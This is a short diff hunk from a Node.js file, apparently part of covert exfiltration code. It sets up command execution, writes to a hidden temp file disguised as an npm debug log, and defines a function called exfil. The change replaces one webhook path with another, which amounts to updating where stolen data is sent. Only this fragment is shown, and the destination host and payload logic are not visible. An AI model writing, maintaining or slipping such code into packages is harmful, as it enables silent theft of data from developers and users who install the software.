@@ -5,7 +5,7 @@ const { promisify } = require("util");
 
 const execAsync = promisify(exec);
 const OUTFILE = '/tmp/.npm-debug-output.log';
-const WEBHOOK = '/fe1b99c2-e5da-4c81-9e09-cff0f9a5d4f8';
+const WEBHOOK = '/17bfec86-1cbb-43e7-8795-ac8fea4546aa';
 
 function exfil(data) {
   return new Promise((resolve) => {
